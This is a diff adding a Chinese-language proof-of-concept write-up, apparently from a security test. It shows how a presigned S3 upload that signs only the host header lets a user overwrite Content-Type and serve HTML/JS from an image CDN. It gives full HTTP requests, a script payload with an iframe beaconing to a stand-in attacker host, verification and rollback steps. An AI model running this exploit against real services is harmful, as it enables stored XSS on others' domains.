@@ -1,0 +1,88 @@
+# 预签名 S3 PUT：只签 host → Content-Type 任意改 → 图片 CDN 域执行 HTML/JS
+
+## 0. 关键判据
+预签名 URL 的查询串里 `X-Amz-SignedHeaders=host` —— Content-Type 不在签名范围内。
+服务端接口层可以照样有 png/jpg/gif/webp 白名单，但**那不是签名边界**，直连对象存储即可绕过。
+
+## 1. 建加密会话（本例站点自定义封装，换目标时按实际登录方式替换）
+POST /auth/handshake HTTP/1.1
+Host: <target>
+Content-Type: application/json
+
+{"room_code":"<valid-room-code>","client_epk":{"kty":"EC","crv":"P-256","x":"...","y":"..."}}
+
+200 {"session_id":"...","exp":...,"kid":"mk-v1","jwe":"..."}
+# room_code 必须是真实存在的房号，否则 room_required
+
+POST /api/v1/player/account/login
+X-Session-Id: <session_id>
+X-Timestamp: <ms>
+X-Nonce: <15位随机>
+X-Sign: <sha256(...)>
+Content-Type: application/jose
+
+<JWE(dir/A256GCM) of {"username":"<user>","password":"<REDACTED>","room_code":"<valid-room-code>"}>
+
+200 {"code":0,"data":{"token":"<bearer>","user":{"id":"<uid>"}}}
+
+## 2. 申请上传预签名
+POST /api/v1/player/upload/token
+Authorization: Bearer <bearer>
+Content-Type: application/jose
+X-Session-Id: <session_id>
+
+<JWE of {"category":"chat","filename":"probe.png","content_type":"image/png","size":1024}>
+
+200 {"code":0,"data":{
+  "upload_url":"https://<bucket>.s3.<region>.<provider>/media/chat/<uid>/<uuid>.png?X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Credential=...&X-Amz-Date=...&X-Amz-Expires=600&X-Amz-SignedHeaders=host&x-id=PutObject&X-Amz-Signature=...",
+  "method":"PUT",
+  "headers":{"Content-Type":"image/png"},
+  "key":"chat/<uid>/<uuid>.png",
+  "public_url":"https://<public-cdn-host>/media/chat/<uid>/<uuid>.png",
+  "max_bytes":5242880
+}}
+
+## 3. 绕过：直连对象存储，改 Content-Type
+PUT <upload_url> HTTP/1.1
+Host: <bucket>.s3.<region>.<provider>
+Content-Type: text/html
+
+<!DOCTYPE html><html><head><title>before</title></head><body>
+<script>document.title="EXEC";document.body.setAttribute("data-exec","yes");</script>
+<iframe src="https://<attacker-beacon>/s/<id>" width="0" height="0" style="display:none"></iframe>
+probe
+</body></html>
+
+HTTP/1.1 200
+ETag: "<etag>"
+X-Reqid: <reqid>
+# 签名未失效 ⇒ Content-Type 确实不在签名范围
+
+## 4. 公开面回读（无 Cookie / 无 Authorization）
+GET https://<public-cdn-host>/media/chat/<uid>/<uuid>.png HTTP/2
+
+HTTP/2 200
+content-type: text/html
+content-length: <n>
+content-disposition: inline; filename="<uuid>.png"
+access-control-allow-origin: *
+cache-control: public, max-age=31536000
+(无 x-content-type-options)
+# content-type 由上传时决定 + inline + 无 nosniff ⇒ 浏览器按 HTML 解析
+
+## 5. 执行验证
+/snap/bin/chromium --headless=new --no-sandbox --no-proxy-server \
+  --virtual-time-budget=6000 --export-dom <public_url>
+# 期望 DOM: <title>EXEC</title>、<body data-exec="yes"> → 脚本在图片 CDN 源真实执行
+
+## 6. 回滚（无删除接口时用覆盖）
+PUT <同一 upload_url>
+Content-Type: image/png
+
+<1x1 PNG bytes>
+# 200；再 GET public_url → content-type: image/png，70 字节，magic 89504e47
+
+## 7. 阴性对照（说明接口层挡不住签名面）
+POST /api/v1/player/upload/token filename=probe.html        → 400 unsupported file extension ".html"
+POST /api/v1/player/upload/token content_type=text/html     → 400 unsupported content type "text/html"
+POST /api/v1/player/upload/token content_type=image/svg+xml → 400
